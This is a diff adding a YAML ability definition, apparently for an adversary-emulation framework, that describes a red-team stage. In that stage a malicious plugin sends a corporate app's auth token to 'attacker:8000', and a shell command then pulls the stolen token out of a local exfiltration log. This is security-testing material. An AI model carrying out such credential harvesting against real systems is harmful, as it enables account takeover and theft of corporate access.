@@ -1,0 +1,25 @@
+- requirements: []
+  name: "BYOD Pivot - Harvest exfiltrated token"
+  description: >-
+    Read the bearer token the compromised corp-app exfiltrated to the
+    red team's listener (stage 4: the malicious plugin loaded via
+    DexClassLoader POSTs the app's stored auth token to attacker:8000).
+  tactic: credential-access
+  technique_id: T1552
+  technique_name: Unsecured Credentials
+  executors:
+  - cleanup: []
+    timeout: 60
+    platform: linux
+    name: sh
+    payloads: []
+    parsers:
+    - module: plugins.stockpile.app.parsers.basic
+      parserconfigs:
+      - source: corp.token
+        edge: ''
+        target: ''
+    command: >-
+      tail -n 1 /opt/attacker-tools/exfiltrated_tokens.log | grep -oE
+      '\{.*\}' | python3 -c "import json,sys; print(json.load(sys.stdin)['token'])"
+  id: 70a495b5-f235-491a-ad01-43bb9a28931a
